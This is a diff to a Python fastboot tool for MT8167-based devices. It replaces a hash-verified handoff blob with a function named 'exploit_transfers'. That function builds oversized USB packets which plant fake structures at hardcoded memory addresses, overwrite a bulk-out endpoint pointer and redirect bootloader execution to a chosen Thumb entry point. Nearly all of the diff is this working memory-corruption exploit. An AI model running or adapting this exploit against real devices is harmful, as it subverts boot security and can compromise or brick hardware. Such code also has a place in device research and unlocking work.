@@ -1,8 +1,7 @@
 from __future__ import annotations
 
 import contextlib
-import hashlib
-import pathlib
+import struct
 import time
 from typing import TYPE_CHECKING, Any
 
@@ -12,13 +11,16 @@ from firebreak.ui import FatalError
 if TYPE_CHECKING:
     from collections.abc import Iterator
 
+BULK_OUT_EP = 0x41E45EC8
+COMMAND_BUFFER = 0x41E44700
 DOWNLOAD_CHUNK = 0x10000
 EP_IN = 0x81
 EP_OUT = 0x01
+FAKE_COUNT = 0x41
+FAKE_REQUEST = COMMAND_BUFFER + 0x140
+FAKE_STATE = COMMAND_BUFFER + 0x100
 FASTBOOT_PRODUCTS = {"crumpet": "OKAYCRUMPET", "doebrite": "OKAYDOEBRITE"}
 FRAME = 64
-HANDOFF_SHA = "6f5c6f91077615008ae44eb6959a29a15637c5ce24c8fc0877b8bd3f3cf6ea93"
-HANDOFF_SPLIT = 8
 IDLE_LIMIT = 6
 INTERFACE = 0
 INTERFACE_IDENTITY = (255, 66, 3)
@@ -26,6 +28,7 @@ PACKET = 512
 PREFIXES = (b"OKAY", b"FAIL", b"DATA", b"INFO")
 PRODUCT_PID = 0x0C01
 PRODUCT_VID = 0x0BB4
+SPLIT = 8
 TELEMETRY_WINDOW = 15.0
 
 
@@ -70,10 +73,10 @@ class Fastboot:
             raise FatalError(message=f"fastboot rejected getvar:{name}: {answer!r}")
         return answer
 
-    def hand_off(self, *, board: str, payload: bytes) -> list[str]:
+    def hand_off(self, *, board: str, entry_thumb: int, payload: bytes) -> list[str]:
         self.ensure(board=board, bundle_size=len(payload))
         self.download(payload=payload)
-        for transfer in transfers():
+        for transfer in exploit_transfers(entry_thumb=entry_thumb):
             self.write_exact(data=transfer, timeout_ms=2000)
         return self.telemetry()
 
@@ -124,18 +127,19 @@ def attach() -> Fastboot:
     return Fastboot(core=core, device=device)
 
 
-def handoff_blob() -> bytes:
-    data = (pathlib.Path(__file__).parent / "mt8167-handoff.bin").read_bytes()
-    if hashlib.sha256(data).hexdigest() != HANDOFF_SHA:
-        raise FatalError(message="the vendored MT8167 handoff blob is corrupt")
-    return data
-
-
-def transfers() -> Iterator[bytes]:
-    blob = handoff_blob()
-    for index in range(HANDOFF_SPLIT):
-        yield blob[index * PACKET : (index + 1) * PACKET]
-    yield blob[HANDOFF_SPLIT * PACKET :]
+def exploit_transfers(*, entry_thumb: int) -> Iterator[bytes]:
+    if not entry_thumb & 1:
+        raise FatalError(message="handoff entry must be a Thumb address")
+    packets = [bytearray(PACKET) for _ in range(SPLIT + 4)]
+    struct.pack_into("<I", packets[0], FAKE_STATE - COMMAND_BUFFER + 0x14, FAKE_COUNT)
+    struct.pack_into("<I", packets[0], FAKE_REQUEST - COMMAND_BUFFER + 4, FAKE_COUNT)
+    struct.pack_into("<I", packets[0], FAKE_REQUEST - COMMAND_BUFFER + 8, entry_thumb)
+    tail = BULK_OUT_EP - (COMMAND_BUFFER + (SPLIT + 3) * PACKET)
+    struct.pack_into("<I", packets[-1], tail, FAKE_STATE)
+    struct.pack_into("<I", packets[-1], tail + 8, FAKE_REQUEST)
+    struct.pack_into("<I", packets[-1], tail + 0x14, 0)
+    yield from (bytes(p) for p in packets[:SPLIT])
+    yield b"".join(bytes(p) for p in packets[SPLIT:])
 
 
 def validate(*, core: Any, device: Any) -> None:  # ruff: ignore[any-type]
